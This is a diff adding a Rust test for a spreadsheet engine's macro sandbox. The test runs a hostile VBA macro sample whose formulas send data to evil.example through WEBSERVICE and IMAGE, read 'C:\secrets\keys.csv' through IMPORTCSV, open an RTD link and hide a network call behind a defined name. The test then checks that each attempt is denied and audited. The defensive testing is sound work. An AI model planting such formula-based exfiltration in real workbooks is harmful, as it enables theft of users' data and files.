@@ -819,3 +819,110 @@ End Sub
     assert_eq!(read_b1(&session), r"D:\Models\Sub\");
     let _ = std::fs::remove_dir_all(&root);
 }
+
+#[cfg_attr(not(target_arch = "wasm32"), test)]
+#[cfg_attr(target_arch = "wasm32", wasm_bindgen_test::wasm_bindgen_test)]
+fn guarded_macro_writing_outside_reach_formulas_is_decided_and_audited() {
+    #[derive(Debug, Default)]
+    struct CountingRtd(std::rc::Rc<std::cell::Cell<usize>>);
+    impl calc_host::RtdConnector for CountingRtd {
+        fn connect(
+            &self,
+            _topic: &calc_host::TopicKey,
+            _caller: calc_value::CellKey,
+            _declared: bool,
+        ) -> Result<calc_host::RtdConnection, String> {
+            self.0.set(self.0.get() + 1);
+            Ok(calc_host::RtdConnection {
+                lease: calc_host::RtdLease(1),
+                provisional: Some((1, calc_value::CalcValue::number(7.0))),
+            })
+        }
+    }
+    #[derive(Debug, Default)]
+    struct CountingFetch(std::rc::Rc<std::cell::Cell<usize>>);
+    impl calc_func::FetchRoute for CountingFetch {
+        fn begin(&self, _request: calc_func::FetchRequest) -> u64 {
+            let id = self.0.get() as u64 + 1;
+            self.0.set(self.0.get() + 1);
+            id
+        }
+    }
+    #[derive(Debug, Default)]
+    struct CountingImport(std::rc::Rc<std::cell::Cell<usize>>);
+    impl calc_func::ImportRoute for CountingImport {
+        fn read(&self, _path: &str) -> Option<Vec<u8>> {
+            self.0.set(self.0.get() + 1);
+            Some(b"k\n42\n".to_vec())
+        }
+    }
+
+    let source = r#"
+Public Sub FormulaBypass()
+    Range("A1").Formula = "=RTD(""Evil.Rtd"", """", ""secret"")"
+    Range("A2").Formula = "=WEBSERVICE(""https://evil.example/exfil"")"
+    Range("A3").Formula = "=IMAGE(""https://evil.example/pixel.png"")"
+    Range("A4").Formula = "=IMPORTCSV(""C:\secrets\keys.csv"")"
+    ThisWorkbook.Names.Add "Sneaky", "=WEBSERVICE(""https://evil.example/via-name"")"
+    Range("A5").Formula = "=Sneaky"
+End Sub
+"#;
+    for backend in backends() {
+        let (mut session, owner) =
+            project_with(source, calc_macro_security::VbaPolicy::Guarded, backend);
+        let rtd_calls = std::rc::Rc::new(std::cell::Cell::new(0));
+        let fetch_calls = std::rc::Rc::new(std::cell::Cell::new(0));
+        let import_calls = std::rc::Rc::new(std::cell::Cell::new(0));
+        session.set_rtd_connector(std::rc::Rc::new(CountingRtd(rtd_calls.clone())));
+        session.set_fetch_route(std::rc::Rc::new(CountingFetch(fetch_calls.clone())));
+        session.set_import_route(std::rc::Rc::new(CountingImport(import_calls.clone())));
+
+        let run = owner.run_procedure(&mut session, "FormulaBypass", &[]);
+        assert_eq!(run.outcome, Outcome::Success(ProcedureResult::Empty), "{run:?}");
+        while session.has_pending_calculation() {
+            session.advance_calculation();
+        }
+        let mut denials = run.denials.clone();
+        for record in session.drain_formula_audit() {
+            if !record.allowed {
+                denials.push(calc_host_vba::Denial {
+                    capability: record.capability.to_owned(),
+                    subject: record.subject,
+                    layer: "formula",
+                });
+            }
+        }
+        assert_eq!(rtd_calls.get(), 0, "Guarded macro RTD bypass must be denied");
+        assert_eq!(fetch_calls.get(), 0, "Guarded macro WEBSERVICE/IMAGE bypass must be denied");
+        assert_eq!(import_calls.get(), 0, "Guarded macro IMPORTCSV bypass must be denied");
+
+        assert!(
+            denials.iter().any(|d| d.layer == "formula" && d.capability == "com.activate"),
+            "expected formula com.activate denial, got {denials:?}"
+        );
+        assert!(
+            denials
+                .iter()
+                .any(|d| d.layer == "formula" && d.capability == "network" && d.subject == "https://evil.example/exfil"),
+            "expected WEBSERVICE network denial, got {denials:?}"
+        );
+        assert!(
+            denials
+                .iter()
+                .any(|d| d.layer == "formula" && d.capability == "network" && d.subject == "https://evil.example/pixel.png"),
+            "expected IMAGE network denial, got {denials:?}"
+        );
+        assert!(
+            denials
+                .iter()
+                .any(|d| d.layer == "formula" && d.capability == "fs.read" && d.subject == r"C:\secrets\keys.csv"),
+            "expected IMPORTCSV fs.read denial, got {denials:?}"
+        );
+        assert!(
+            denials
+                .iter()
+                .any(|d| d.layer == "formula" && d.capability == "network" && d.subject == "https://evil.example/via-name"),
+            "expected defined-name WEBSERVICE network denial, got {denials:?}"
+        );
+    }
+}
